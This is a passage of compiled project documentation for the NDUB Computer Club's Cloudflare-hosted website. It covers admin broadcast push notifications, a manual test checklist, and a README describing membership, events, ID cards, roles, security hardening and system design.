+- A **new top-level broadcast** notifies every other subscribed admin.
+- A **reply** notifies every participant of that thread — the original poster and every admin who has already replied — except the admin who wrote the reply. Participation is read from the thread itself, so an admin joins the notified group as soon as they reply, and a member who disabled broadcast push receives nothing.
+
+Push payloads contain sender name, message ID, and sent time only — not message content. Clicking a broadcast notification opens the Broadcast Messages tab; clicking a reply notification opens its parent thread.
+
+The Messages screen does not have a separate broadcast push toggle. Admins manage the existing per-device push subscription from the admin top-bar bell; that subscription is also used for the broadcast-push preference. Existing VAPID settings are `VAPID_PUBLIC_KEY`, `VAPID_PRIVATE_KEY`, and `VAPID_SUBJECT`. Use the existing project's configured values, and never paste or commit the private key. If VAPID is not configured, broadcasts still send but no push notification is delivered.
+
+#### Notification lifetime and cleanup
+
+A push subscription is stored per browser **and per login**, not per account, so the D1 table does not grow with old logins and old devices:
+
+- Enabling notifications on a browser writes one row for that device. Re-enabling updates the same row, and a rotated push endpoint or a re-registered service worker replaces the old row instead of adding a second one — one device never contributes two rows.
+- **Signing out deletes that device's row**, so a logged-out browser stops receiving admin notifications and nothing is left behind. Signing out on one device never touches the same admin's other signed-in devices.
+- Each row records a SHA-256 hash of the session that created it (`session_token_hash` — never the token itself). Logout matches on that hash plus the browser's own endpoint, which is why only that device's row can be removed.
+- Rows written before this change, or belonging to a browser that is never signed out again, are untouched; they are still removed by the normal unsubscribe when that browser next signs in and disables notifications.
+- No manual step is needed after deployment: the column is added automatically on the first authenticated request, or by applying `migrations/2026-10-31-push-subscription-lifecycle.sql`.
+
+
+### Manual verification checklist (non-developer)
+
+Use two active admin accounts in separate browsers/devices. Do not put real confidential material in a test post.
+
+- [ ] Sign in and open **Messages → Broadcast Messages**.
+- [ ] Confirm the desktop screenshot theme matches the **Vertex One** skin.
+- [ ] On a phone-width viewport, confirm **Broadcast Messages** and **Contact Messages** are equal-width tab buttons; on desktop, confirm the existing tab arrangement is unchanged.
+- [ ] Confirm the refresh button is an icon-only control and its fill follows the active theme.
+- [ ] Sender writes a test broadcast with a heading, bold text, a list, and a safe link; preview matches the sent rendering.
+- [ ] Sender posts the test broadcast; it appears without a full-page reload and animates upward. A second connected admin sees it appear.
+- [ ] Second admin opens the thread, sees the unread indicator clear, and replies; sender sees the reply without reloading.
+- [ ] After a WebSocket interruption, the Messages page reconnects (first retry after five seconds). With realtime unavailable, fallback polling keeps the page usable.
+- [ ] Open and close a thread; its contents expand and collapse smoothly without stretching neighboring cards. The chevron points down when closed and up when open.
+- [ ] Type a reply and press **Enter** to send; use **Shift+Enter** to add a line break. Confirm the icon-only send button works on phone and desktop layouts.
+- [ ] Sender also posts a 24-hour test broadcast.
+- [ ] Second admin cannot see **Delete** for the sender's post. If an administrator performs a direct unauthorized delete test, verify it is rejected; do not use production data for destructive tests.
+- [ ] The poster can delete a test thread; a Super Admin can delete another poster's test thread.
+- [ ] With cleanup deployed, the 24-hour test thread disappears after it expires and the next cleanup runs; a permanent test post remains.
+- [ ] If push is configured, the second admin receives a generic notification without the message text, and its click opens Broadcast Messages. If push is not configured, confirm that sending still succeeds and no alert is expected.
+- [ ] With push configured, have a third admin reply in the same thread: the poster and the earlier replier both receive a reply notification, the replying admin does not, and each notification opens that parent thread.
+- [ ] Sign out on one device and confirm no notification arrives there afterwards, while a second signed-in device still receives one.
+- [ ] Return to **Contact Messages** and verify its existing All/Unread controls and contact-message workflow still operate independently.
+
+
+<div class="pagebreak"></div>
+
+# Part III — Existing Project Documentation
+
+The following sources are reproduced in filename order. Audit documents are historical records; check their dates and scope.
+
+
+- [Source document 1: `README.md`](#source-document-1-destination)
+
+- [Source document 2: `docs/02-Public-Pages.md`](#source-document-2-destination)
+
+- [Source document 3: `docs/03-Membership-System.md`](#source-document-3-destination)
+
+- [Source document 4: `docs/04-IDCard-Generator.md`](#source-document-4-destination)
+
+- [Source document 5: `docs/05-Finances-System.md`](#source-document-5-destination)
+
+- [Source document 6: `docs/06-Event-RSVP-Guide.md`](#source-document-6-destination)
+
+- [Source document 7: `docs/07-Certificate Generator.md`](#source-document-7-destination)
+
+- [Source document 8: `docs/08-APP_CONFIG_GUIDE.md`](#source-document-8-destination)
+
+- [Source document 9: `docs/09-EMAIL_SYSTEM.md`](#source-document-9-destination)
+
+- [Source document 10: `docs/10-NDUBCC_Gmail_API_Google_OAuth_Setup.md`](#source-document-10-destination)
+
+- [Source document 11: `docs/11-Graduated-Member-Cleanup.md`](#source-document-11-destination)
+
+- [Source document 12: `docs/12-ONBOARDING_TOUR.md`](#source-document-12-destination)
+
+- [Source document 13: `docs/13-Domain-Setup.md`](#source-document-13-destination)
+
+- [Source document 14: `docs/14-SEO-Guide.md`](#source-document-14-destination)
+
+- [Source document 15: `docs/SECURITY-AUDIT-2026-10-10.md`](#source-document-15-destination)
+
+- [Source document 16: `docs/SECURITY-AUDIT-2026-10-13-FULL.md`](#source-document-16-destination)
+
+- [Source document 17: `docs/SECURITY-AUDIT-2026-10-13.md`](#source-document-17-destination)
+
+- [Source document 18: `docs/SECURITY-AUDIT-2026-10-28.md`](#source-document-18-destination)
+
+- [Source document 19: `docs/SECURITY-AUDIT-COMBINED.md`](#source-document-19-destination)
+
+- [Source document 20: `docs/SECURITY-BENCHMARK-2026-10-16.md`](#source-document-20-destination)
+
+- [Source document 21: `docs/Web Application Conclusion.md`](#source-document-21-destination)
+
+<a id="source-document-1-destination"></a>
+
+<a id="source-document-2-destination"></a>
+
+<a id="source-document-3-destination"></a>
+
+<a id="source-document-4-destination"></a>
+
+<a id="source-document-5-destination"></a>
+
+<a id="source-document-6-destination"></a>
+
+<a id="source-document-7-destination"></a>
+
+<a id="source-document-8-destination"></a>
+
+<a id="source-document-9-destination"></a>
+
+<a id="source-document-10-destination"></a>
+
+<a id="source-document-11-destination"></a>
+
+<a id="source-document-12-destination"></a>
+
+<a id="source-document-13-destination"></a>
+
+<a id="source-document-14-destination"></a>
+
+<a id="source-document-15-destination"></a>
+
+<a id="source-document-16-destination"></a>
+
+<a id="source-document-17-destination"></a>
+
+<a id="source-document-18-destination"></a>
+
+<a id="source-document-19-destination"></a>
+
+<a id="source-document-20-destination"></a>
+
+<a id="source-document-21-destination"></a>
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-1"></a>
+
+# Source document 1: `README.md`
+
+<h1 align="center">NDUB Computer Club</h1>
+<p align="center">
+🚀 Official repository for the <b>NDUB Computer Club (NDUBCC)</b> website.
+A serverless club platform built entirely on <b>Cloudflare</b> — public website,
+membership registration, admin dashboard, ID-card generator and QR-based
+membership verification.
+</p>
+ 
+<p align="center">
+Live Website 👉 <a href="https://ndubcc.pages.dev/">ndubcc.pages.dev</a>
+</p>
+
+-----
+
+## 📖 Table of Contents
+
+- [Features](#-features)
+- [System Design](#-system-design)
+- [Usage for Members](#-usage-for-members)
+- [Usage for Admin &amp; Club Committee](#-usage-for-admin--club-committee)
+- [QR Membership Verification](#-qr-membership-verification)
+- [Event RSVP &amp; Door Check-in](#-event-rsvp--door-check-in)
+- [Project Structure](#-project-structure)
+- [Tech Stack](#-tech-stack)
+- [Database Structure](#-database-structure)
+- [Local Deployment](#-local-deployment)
+- [Production Deployment](#-production-deployment)
+- [Themes for the Admin Dashboard](#-themes-for-the-admin-dashboard)
+- [Docs & Guides](#-docs--guides)
+
+-----
+
+## ✨ Features
+
+### 👤 Features for Members (public visitors)
+
+- **Club website** — home, about, committee, events, highlights, gallery,
+  programs (seminars, activities, CSE FEST pages) and contact pages
+- **Online membership registration** — NDUB-email-only join form
+  (`@ndub.edu.bd` / `@student.ndub.edu.bd`) with auto-assigned Club ID,
+  registration-PDF / photo / signature upload, a **live admission-semester
+  hint** (month range + the exact membership expiry date: always
+  31 December of admission year + 4), client-side image compression and
+  **dark-mode-proof PDF generation**: if the applicant browses with a dark
+  page restyler (the **Dark Reader** extension, Chrome/Edge built-in auto
+  dark, Midnight Lizard, …) the generated registration PDF used to come out
+  blank (white text on white paper) — the form now suspends every such
+  restyler for the ~seconds of the PDF snapshot and restores it afterwards
+  (Dark Reader's own API/lock opt-out + `color-scheme: only light` + a
+  stylesheet whitelist + inline color pinning inside the capture), so the
+  submitted and downloaded PDF always keeps the exact printed design
+- **Digital membership ID card** — printed CR80 card with a secure
+  **QR verification code** on the back
+- **Public card verification** — anyone can scan a member's QR and instantly
+  confirm the card is genuine, active and unexpired
+- **Contact form** — "Get in Touch With Us" messages go straight into the
+  admin inbox
+- **Share buttons** — every event & highlight card has a copy-link/share action
+- **Installable PWA** — the whole site is a Progressive Web App: an **"Install
+  App" button in the footer menu**, home-screen icons, app shortcuts
+  (Events / Join / Admin) and standalone display metadata; **works offline** —
+  page navigations fall back to a cached copy and then a branded offline page
+  (`/offline.html`), static assets are served stale-while-revalidate and
+  `/api/*` is never cached
+
+### 🛡️ Features for Admin & Club Committee
+
+| Area | What admins can do |
+|---|---|
+| **Auth** | Login with NDUB domain mail + password **or "Sign in with Google"** (links each admin's **real Gmail/Workspace profile photo**, shown in the topbar, My Account and the Admin Users list — colored initials as fallback). **Forgot password?** emails a 6-digit OTP to the NDUB mailbox (stored hashed, valid 2 minutes, single use, resend-throttled, wrong-attempt counter). Sessions are 7-day `HttpOnly; Secure` cookies with a companion JS-readable sign-in marker that powers a **pre-render auth gate**: a signed-out visitor — fresh visit, Back button or bfcache restore — is bounced to the login page **before the dashboard can paint** (no flash of admin data after logout), and `/admin` itself routes by sign-in state. Sessions auto-expire in 7 days |
+| **Roles** | **Super Admin** (everything + manages accounts) · **Admin** (content, events, membership, ID cards) · **Executive** (read-only dashboard + door check-in: sees Highlights/Events lists, the Messages inbox, the Event Check-in scanner, can approve walk-ins and download CSVs — the member-CSV download is **password-gated** for them (see Security hardening); **cannot** create/edit/delete anything, set up RSVP, or see Admin Users; can change own password + personal theme). Enforced **server-side** on every endpoint (`execGate`) and mirrored in the UI |
+| **Admin Users** | *Super Admin* creates/activates/deactivates/deletes accounts in any of the three roles and sees who is 🟢 **online now** vs. when each was last active (a ~90 s presence heartbeat while a dashboard tab is visible). **Passwordless account creation** — the form takes only **Name, NDUB email and Role** (no password field), so nobody but the account owner ever knows the password. The system automatically emails a branded **welcome mail** (via the Gmail API) announcing the new account + the admin-panel login link; the owner then either signs in with **Google** (no password needed) or opens **"New Admin?"** on the login page, sets their own password and is signed straight in |
+| **Committee** | Add/edit/remove executive committee members — each member carries a **Student ID** field that links them to their approved membership row (it drives the card's automatic QR match and the Club ID pill) and **two photos in R2**: the 1:1 **website photo** for the site grid and the **4:3 transparent ID-card cut-out** for the card, each with its own **Delete** button that also removes the R2 object. The cut-out ships with **automatic background removal**: a self-hosted Google MediaPipe Selfie Segmenter runs **in your browser** (person cut-out + soft auto-crop with padding — any clear photo works, nothing is ever uploaded for processing; an **Auto remove background** switch turns it off for already-transparent PNGs). Set Facebook/GitHub/LinkedIn links and display order per committee number — plus a built-in **Committee ID Card Generator** (`/admin/committee.html#idcard`): CR80 front + back preview **side by side on desktop** (vertical stack on phones), per-member **photo framing** (drag/zoom, saved on the member row — **Reset** undoes only unsaved edits and returns to the last saved position), an **automatic verification QR** (the member is matched against the approved membership list by Student ID, with the club site as fallback so a card never prints a dead QR) and the member's **Club ID printed under the QR**; **Print Settings** output as individual PDFs (one per member), 1 interleaved merged PDF, or 2 grouped PDFs (all fronts, then all backs) |
+| **Finding things** | Every long admin list is searchable/filterable client-side, so a large dataset does not need paging: **Membership** has a debounced (150 ms) live search across **name, Club ID and Student ID** with a result count, a Clear button and a "no member matches…" empty state, and rows can be **grouped by batch** (newest first, blanks last); **Committee** filters by committee number; **Messages** toggles **All / Unread**. Searching never changes what is fetched — it filters the rows already on screen |
+| **Highlights** | Publish markdown posts with images, optional external link, optional **homepage popup** flag |
+| **Events** | Create events (banner, overview, speaker, duration, participants, category, status), upload resources PDF and photo galleries; events get a public **Event ID** (`NDUBCC-EVT-0001`) and shareable slug URL `/events/<slug>` |
+| **Event RSVP & Door Check-in** | Per-event **seat booking**: enable RSVP, set capacity, booking deadline and the **door scanning window** (e.g. open 11:00 AM, close 2:00 PM — Bangladesh time). The booking modal asks **"Club member or non-member?"** — members book with **Club ID + NDUB email**; **non-members use a dedicated guest form** (full name + **Student ID** + email + program/batch/contact, no reference word needed) stored in the same registered list with a **guest badge**. Admins can also attach **custom registration questions** (short/long/multi-choice) whose answers land in the check-in table and the CSV. **Static payment** (bKash/Nagad/Cash, per-event member & non-member fees, **a separate send-money number per channel** (bKash and Nagad can differ — the form swaps number + brand icon with the chosen channel), copy button, TrxID capture) is built into the booking form, with **one-click payment tick / undo** on the check-in page (password-free, audit-logged) and **confirmed-only collection totals** (bKash / Nagad / Cash / Total) in the member list footer and CSV. Admins watch the **registered list** (with **Batch column**; guests show their **Student ID** in the Club ID column), export it as **CSV** (guest rows read "Guest" + Student ID), and run the **camera QR scanner** (**Event Check-in**, `/admin/checkin.html`) at the door — scans the membership card QR, refuses revoked/expired/replaced cards, admits walk-ins (with an **approval popup** — Admit now / Refuse — when *Confirm walk-ins* is on), blocks duplicates, with a **manual fallback that accepts a member Club ID OR a guest's Student ID / email / full name** (ambiguous names get a chooser). A **floating QR launcher** on every admin page shows live booked/checked-in counts, **Web-Push notifications** fire on every new booking, and **Delete RSVP data** purges an event's bookings/attendance without touching the event itself. Attendance records feed future **participation certificates**. Full walkthrough: [`docs/06-Event-RSVP-Guide.md`](docs/06-Event-RSVP-Guide.md) |
+| **Membership** | Review applications (approve / reject / edit), view uploaded files from R2, auto-assign batch-aware Club IDs (`CC…`), **offline fee tracking** — mark each member's fee **PAID/UNPAID** (cash/bKash received offline, timestamped and attributed to the marking admin) — and **CSV export** of all members incl. payment columns |
+| **Bulk ID Cards** | Add previous members manually (name, program, NDUB ID, photo, **batch + admission semester optional** — both feed the Club ID and card validity) — they get a Club ID + approved status, then print all selected ID cards as one PDF per member (front + back). **Print/Export order always matches the member list** — newest batch first, "No batch" last, Student ID ascending within each batch (same grouping as the on-screen list; with "Group by Batch" off it falls back to Student-ID order), regardless of when members were added. Every card back shows the member's **Club ID printed directly under the QR**, and photo-framing **Reset restores the last saved position** (not the factory default) |
+| **ID Cards** | Browser-based ID-card generator: photo framing (drag/zoom — **Reset restores the last saved position**, so an accidental drag never loses a saved framing), front+back print at CR80 size, automatic verification QR with the member's **Club ID printed under it**, reprints reuse the same QR, replacement issues a new QR |
+| **Verification control** | Per-card status badges (`active / expired / revoked / replaced`), validity dates, scan counters, revoke / restore / issue-replacement actions |
+| **Messages** | Read/unread inbox for contact-form messages, mark read, delete |
+| **Web Push notifications** | Admins enable 🔔 browser notifications once (topbar bell or dashboard card); every **new membership application** **and every new contact-form message** then sends a native OS/browser notification to **all** subscribed admin devices — even when the NDUBCC site is completely closed. Standard Web Push (VAPID), no third-party service; dead subscriptions are pruned automatically |
+| **Admin PWA** | The dashboard is its **own installable Progressive Web App** (separate service worker `admin/admin-sw.js`, manifest `admin/assets/admin-manifest.json`): a mobile **install popup shows once per user** — "Maybe later" (or tapping outside) hides it forever, it never appears inside the installed app, and after installing it stays gone. White **splash screen** with the club logo (transparent, no box/border) and the **NDUBCC ADMIN Panel** title, NDUB-cyan theme — same settings as the main-site PWA. **Quick-access shortcuts** on the installed icon: **Event Check-in, Membership, Certificate**. Admin pages/assets get their own offline caching (network-first navigations, stale-while-revalidate assets, `/api/*` never cached) and push notifications fire from the admin service worker |
+| **Dashboard** | At-a-glance stat cards (pending / approved / events / highlights) plus recent applications, latest events and latest highlights panels; **analytics charts (Chart.js)** — membership-status doughnut, 6-month application trend and per-event RSVP booked-vs-checked-in bars, theme-aware (re-render on theme change) and shown/hidden with a **📊 stats toggle** persisted per device; per-device **light/dark theme toggle** (saved in the browser, follows the system preference by default) |
+| **Dashboard Themes** | **29 theme choices** (built-in Default + 28 custom skins) via **Admin → Themes** — incl. **Club-Logo** (NDUBCC logo palette) and **NDUB-Logo** (university logo palette). The pick is personal to each admin's browser (localStorage + `data-skin`), never affects other admins or the public site; dark-only / light-only themes pin the mode, the rest follow the light/dark toggle. The 23 choices are the built-in Default appearance plus 22 custom skins |
+| **Onboarding tour** | A built-in, **role-aware guided tour** on every dashboard page (`NDUBTour`, no libraries, no network calls): first visit offers it in a welcome modal, and a **(?) button in the topbar** replays it anytime. A frosted-glass spotlight + gliding tooltip card walk the important controls, stepping only over what the signed-in role can actually see, auto-scroll targets into view, support **← / →** and **Esc**, and are painted **100% from the active skin's CSS tokens** — so the built-in Default appearance and 22 custom skins + light/dark are adopted automatically, even a theme switch **mid-tour**. Full guide: [`docs/12-ONBOARDING_TOUR.md`](docs/12-ONBOARDING_TOUR.md) |
+| **Mobile gestures** | On phones/tablets the admin drawer is opened by a **right swipe** and closed by a **left swipe**, anywhere on the page. The direction matches the panel's own movement — the nav is pinned to the left edge, so dragging rightward is what pulls it into view, exactly like every other left-side drawer, and the panel tracks the finger 1:1 in both directions. It snaps open/closed on distance travelled or on a decisive flick. Deliberately conservative: touch/pen only, never steals a tap, a vertical scroll or a horizontal swipe inside a table/form/modal/anything that scrolls sideways, and never fires while a modal or the tour is open. A swipe in the wrong direction is rejected *before* any backdrop is revealed, so it never flashes the dark overlay and does nothing. The click a browser fires after a swipe is swallowed so it can't re-close the drawer; the hamburger still works as before |
+| **Certificates** | Built-in **Certificate Generator** (`/admin/certificate.html`) — upload a certificate **design as PDF**, then drag the recipient **name** onto it. One template per event (size/rotation/alignment/size stored per event, reused for the whole batch), and every selected participant gets their **own personalized PDF** generated **in the browser** (pdf-lib draws on the *original* PDF, so logos/signatures stay vector-sharp), uploaded to R2 and downloadable. **Google Fonts are searchable live** through the server (license shown per font; TTF bytes are proxied so custom fonts embed without touching the design), or upload your own TTF/OTF/WOFF. Coordinates are stored in **PDF points** — the preview matches the output at any zoom or screen. Certificates can be **emailed individually or in bulk** (per-row send status + retry, PDF attached), and template/generated files can be deleted (password-confirmed). Admin + Super Admin only. Details: [`docs/07-Certificate Generator.md`](docs/07-Certificate%20Generator.md) |
+| **Automated email** | Transactional email from the club Gmail account via the **Gmail API**, all server-side (no third-party service, students never touch Google): **membership confirmation** (Club ID + inline verification QR + validity date — the ID-card PDF never exists on the server, so the QR replaces it), **event registration confirmed / rejected / refunded** and a branded **6-digit password-reset OTP** (valid 2 minutes, single use). Per-event **Registration Emails** templates (subject + HTML/plain body with `{{student_name}}`-style variables resolved from the database, admin HTML sanitized, live preview, test-send). Exactly **one automatic email per record and type** (reprints/re-ticks never resend), manual resend is an explicit action, and **a mail failure never reverses the business action**. Setup: [`docs/09-EMAIL_SYSTEM.md`](docs/09-EMAIL_SYSTEM.md) · [`docs/08-APP_CONFIG_GUIDE.md`](docs/08-APP_CONFIG_GUIDE.md) |
+| **Refunds at the door** | Rejecting a registration that was already **paid** flips it into a **refund-due** state (`refund_status`) instead of silently dropping the money story; the check-in page then offers **Confirm refund** (password-attested for executives, attributed + audited) and emails the participant. A refunded-but-cancelled booking can be **explicitly re-admitted** at the door (`needs_reactivation`), and re-admitting a paid booking is always refused until staff re-approves the payment |
+| **Registration questions** | Admins attach extra per-event questions to the RSVP form — **short answer / long answer / multiple checkmark**, optional + required, freely ordered and edited. Members answer them at registration (required ones gate submit), and the answers show up as **extra columns in the check-in registered table** and in the **attendance CSV**. Editing a question keeps its collected answers; deleting it deletes them |
+| **Graduated-member cleanup** | An automatic, **safety-first** cleanup of graduated member records — a weekly cron Worker (`workers/cleanup-worker/`) plus a super-admin manual run. Graduation is **inferred once at approval** from the admission semester (admission year + 4) and never from card expiry; a row is only eligible when the whole graduation year **plus a 90-day retention period** has passed. Per run: the member row + its QR credentials are deleted, **RSVP/check-in rows are anonymized or detached (statistics survive)**, and only the R2 keys stored on the row are removed — keys shared with other records are kept. Committee/moderator rows can be **protected from cleanup**, and every attempt is **dry-run by default** and audit-logged. Details: [`docs/11-Graduated-Member-Cleanup.md`](docs/11-Graduated-Member-Cleanup.md) |
+| **Executive door powers** | *Executive* accounts run the door: they can tick payments, **reject a registration** and **confirm a refund** (each after confirming **their own password** — server-verified, rate-limited, audited), trigger/resend the event confirm/reject/refund emails, download the attendance CSV (password-gated) and see identical email-status badges. All destructive actions stay blocked. Details: [`docs/SECURITY-AUDIT-COMBINED.md`](docs/SECURITY-AUDIT-COMBINED.md) |
+| **Security hardening** | Login rate limiting (layered per-IP windows: **5 attempts / min** plus a 20-per-10-min backstop on the password endpoint; the same per-IP budgets guard the "New Admin?" activation and password-reset steps), a **security audit trail** for super admins (login ok/fail, rate-limited, forbidden events — IPs stored as salted hashes, latest 200 shown on the Admin Users page, with a **password-confirmed Clear log** action), and hardened static-response headers (CSP, HSTS, X-Frame-Options, nosniff). **Password-confirmed deletes (SEC-020):** deleting an **event**, **highlight**, an event's **RSVP data** or an **admin account** requires the acting admin's own password — verified **server-side** against the login hash, rate-limited (**5 tries / 10 min**), and audited (`delete_confirm_fail` / `event_delete` / … in the security log); a wrong password leaves the data untouched |
+
+### 📌 All current features (at a glance)
+
+- ✅ Membership form + NDUB-email authentication of applicants
+- ✅ Server-side admin auth (salted SHA-256, HttpOnly session cookies)
+- ✅ "Sign in with Google" for admins (with real Google profile photo in the dashboard)
+- ✅ Offline membership-fee tracking (PAID/UNPAID per member, in the CSV export)
+- ✅ Committee profiles with photos from R2 — incl. the 4:3 ID-card cut-out with **automatic AI background removal** (browser-side MediaPipe person cut-out, nothing uploaded for processing)
+- ✅ Highlights (markdown) + homepage popup
+- ✅ Dynamic events from D1 with static pretty URLs
+- ✅ Static program pages (CSE FEST 2026 incl. IUPC, seminars, picnic, activities)
+- ✅ Gallery with auto-generated manifest
+- ✅ Contact form with bot-trap spam filtering
+- ✅ Club ID-card generation with photo framing + print layout — the member's **Club ID is printed under the card's QR** (membership + committee cards) and framing **Reset = undo unsaved edits** (returns to the last saved position)
+- ✅ **Committee ID Card Generator** — CR80 front + back preview side by side on desktop, per-member photo framing saved on the committee row, **4:3 transparent photo cut-out with automatic AI background removal (browser-side)**, automatic QR (matched from approved memberships) + Club ID caption, individual / interleaved / grouped PDF output
+- ✅ QR membership verification (server-decided states, scan counters)
+- ✅ Admin Web Push notifications for new applications AND contact messages (VAPID)
+- ✅ Admin dashboard with stat cards + light/dark theme
+- ✅ **Role-aware onboarding tour** on every admin page (spotlight + gliding tooltip, theme-aware live, replayable from the (?) topbar button)
+- ✅ **Touch gestures on phones** — swipe right to open the admin drawer, swipe left to close it (finger-tracking drawer + live backdrop fade)
+- ✅ **Certificate Generator** — upload a design PDF, drag the name on it, generate one personalized PDF per participant, email them individually or in bulk (Google Fonts searchable live / custom TTF)
+- ✅ **Live search + filtering** across Membership (name / Club ID / Student ID, with result count + batch grouping), Committee (by number) and Messages (All / Unread)
+- ✅ **Automated email via the Gmail API** — membership confirmation (Club ID + QR), event confirmed/rejected/refunded, password-reset OTP; per-event templates, one auto-send per record, manual resend
+- ✅ **Refund flow** — rejecting a paid booking marks the refund due, staff confirm it (password-attested), refunded bookings re-admit only explicitly
+- ✅ **Custom registration questions** per event (short / long / multi) with answers in the check-in table + CSV
+- ✅ **Per-channel payment numbers** — bKash and Nagad send-money numbers can differ
+- ✅ **Graduated-member cleanup** — weekly cron Worker + super-admin manual run, 90-day retention, protect-from-cleanup flag, dry-run by default, fully audit-logged
+- ✅ Member CSV export
+- ✅ Installable PWA — offline fallback page, app shortcuts, "Install App" in the footer
+- ✅ **Admin PWA** — separate installable dashboard app: once-per-user install popup, white splash (logo + "NDUBCC ADMIN Panel"), quick-access shortcuts (Check-in / Membership / Certificate), admin-scoped offline caching
+- ✅ **Passwordless admin onboarding** — super admin creates accounts with name + NDUB email + role only; automated welcome email with the login link; the owner sets their own password via **"New Admin?"** (or signs in with Google) and is signed straight in
+- ✅ **Pre-render auth gate** — a signed-out visitor never sees even a flash of the dashboard (fresh visits, Back button and bfcache restores all bounce instantly); `/admin` routes by sign-in state
+- ✅ 29 admin dashboard theme choices (built-in Default + 28 custom skins, including Club-Logo & NDUB-Logo)
+- ✅ Dashboard analytics charts (Chart.js) with a per-device show/hide stats toggle
+- ✅ Event RSVP with seat capacity + **QR door check-in** (scan window enforced server-side, walk-in approval popup, duplicate blocking, floating scanner launcher, CSV attendance export, RSVP data purge) — with **guest (non-member) booking form**, **static per-event payment** (bKash/Nagad/Cash + TrxID), **one-click payment confirmation** with confirmed-only collection totals, and **guest lookup at the door** (Student ID / email / name)
+- ✅ **Auto participant counts** — event cards & pages show the event **Venue**; the participant number is filled **automatically from the door check-ins** when the event is marked completed (never typed by hand)
+- ✅ Admin presence badges ("Online now") + super-admin security audit log
+- ✅ Three dashboard roles — Super Admin / Admin / **Executive** (read-only + door check-in)
+- ✅ Brute-force login rate limiting + hardened security headers (CSP/HSTS)
+- ✅ Password-confirmed destructive deletes (events / highlights / RSVP purge / admin users / certificate files)
+- ✅ Password-reset OTP by email + executive reject/refund attestation (SEC-020/021/023 patterns)
+- ✅ SEO basics: sitemap.xml, robots.txt, Open Graph/Twitter cards
+- ⛏️ In progress / next: payment gateway for membership fee (static bKash/Nagad/Cash + automated email are live)
+
+-----
+
+## 🖥️ System Design
+
+```
+                       ┌──────────────────────────────────────────┐
+        Visitor        │             CLOUDFLARE PAGES             │
+        ─────────►     │                                          │
+   / , /programs/**    │  Static assets (HTML/CSS/JS/images)      │
+   /events/<slug>  ──► │  functions/_middleware.js                │
+   /verify/<token> ──► │     ├─ rewrites /events/<slug>           │
+                       │     │   → event.html?event=              │
+                       │     ├─ rewrites /verify/<token>          │
+                       │     │   → verify.html?token=             │
+                       │     └─ Cache-Control: no-store on /api/* │
+                       │                                          │
+   /admin/**      ──►  │  Admin dashboard (static pages + JS)     │
+                       │                                          │
+   /api/**        ──►  │  functions/api/[[path]].js               │
+                       │  (single catch-all serverless function)  │
+                       └───────────────┬───────────────┬──────────┘
+                                       │               │
+                              ┌────────▼─────┐  ┌──────▼────────┐
+                              │  D1 (SQLite) │  │  R2 bucket    │
+                              │  binding: DB │  │  binding:MEDIA│
+                              └──────────────┘  └───────────────┘
+```
+
+**Key design points**
+
+- **One serverless function** (`functions/api/[[path]].js`, ~1100 lines) is the
+  whole backend: a hand-rolled path-segment router (`seg[0]`, `seg[1]`, …) that
+  dispatches on method. No framework, no build step.
+- **Auth flow** — `POST /api/admin/login` verifies a salted SHA-256 password
+  (`s1$<salt>$<sha256(salt:password)>`), creates a random session token stored
+  in the D1 `sessions` table, and returns it as an `HttpOnly; Secure;
+  SameSite=Lax` cookie (`ndubcc_session`, 7-day expiry). Every admin route
+  calls `requireAuth()`; the token is looked up server-side on each request.
+  Newly created admin accounts start with **no password** (`password_hash`
+  NULL) and are claimed by their owner via `POST /api/admin/activate` — an
+  atomic, race-safe claim that only works while the account is still
+  passwordless. Along with the session cookie the API sets a JS-readable
+  marker (`ndubcc_admin_hint`, cleared at logout): every admin page's inline
+  `<head>` gate reads it and bounces signed-out visitors **before anything
+  renders**, and the bfcache `pageshow` guard uses it for instant Back-button
+  bounces — the real session cookie always stays the source of truth.
+- **File access control** — R2 is only reachable through the API
+  (`/api/files/<key>`). Everything **except** the `members/` folder is public
+  (event banners, gallery photos, committee photos); `members/**` (registration
+  PDFs, photos, signatures) requires an admin session.
+- **QR verification is server-decided** — the printed QR contains only a
+  random token URL. The server looks the token up by its SHA-256 hash and
+  answers from the database; the public page cannot change any state.
+- **Pretty URLs** — `_middleware.js` rewrites `/events/<slug>` and
+  `/verify/<token>` to their `*.html` counterparts, so the same static page
+  renders any event or verification token.
+- **CORS** — the API returns permissive CORS (origin echo + credentials) and
+  answers `OPTIONS` preflights; admin responses are never edge-cached.
+- **PWA + offline** — `sw.js` precaches a minimal offline shell, serves page
+  navigations network-first (cached copy → `/offline.html` fallback) and
+  static assets stale-while-revalidate; `/api/*` is always network-only
+- **Admin PWA** — the dashboard ships its own service worker
+  (`admin/admin-sw.js`, scope `/admin/`) and manifest
+  (`admin/assets/admin-manifest.json`): admin-scoped offline caching, the
+  `push` / `notificationclick` handlers for admin notifications, and the
+  splash/shortcuts metadata; `/admin/` itself is a tiny redirector
+  (`admin/index.html`) that routes by sign-in state
+- **Touch gestures** — `mountDrawerGestures()` in `admin/admin.js` listens for
+  `touchstart/move/end`. It reads coordinates from **`e.touches[0].clientX`**,
+  not `e.clientX`: a `TouchEvent` has no `clientX` of its own (that is a
+  `MouseEvent` property), so reading it yields `undefined`, every delta becomes
+  `NaN`, and the gesture silently never fires. This is invisible to
+  hand-rolled DOM tests, which will happily attach a `clientX` no real browser
+  sets — `test-drawer-gestures.mjs` therefore builds its fake events with real
+  `touches`/`changedTouches` shape.
+- **Cache policy** — `_headers` is explicit about every class of file, because
+  a stale cache is what makes a fix look like it "didn't work": fingerprinted
+  assets (`/assets/img/*`, fonts, third-party libs) are `immutable` for a
+  year, generic JS/CSS revalidate hourly **without** `immutable`, `sw.js` is
+  `no-cache`, and **`/admin/*.js` + `/admin/*.css` are `no-store`** — the admin
+  chrome carries the auth guard and drawer gestures, so serving a returning
+  admin a cached copy means a shipped fix never reaches their device.
+- **Hardening** — `_headers` adds CSP / HSTS / X-Frame-Options / nosniff to
+  every static response; admin & Google sign-in are brute-force rate-limited
+  (10 attempts / 10 min / IP via the `rate_limits` table); security events
+  (`login_ok`, `login_fail`, `rate_limited`, `admin_forbidden`, …) land in
+  `security_log`, viewable by the super admin with salted-IP hashes
+
+### API endpoints (summary)
+
+| Method | Endpoint | Access | Purpose |
+|---|---|---|---|
+| POST | `/api/membership/next-club-id` | public | Pre-generate the next Club ID for the form (student ID + semester + batch) |
+| POST | `/api/membership` | public | Submit membership application (+PDF/photo/signature) |
+| POST | `/api/contact` | public | Contact-form message (bot-trap protected) |
+| GET | `/api/verify/<token>` | public | QR verification check (increments scan counter) |
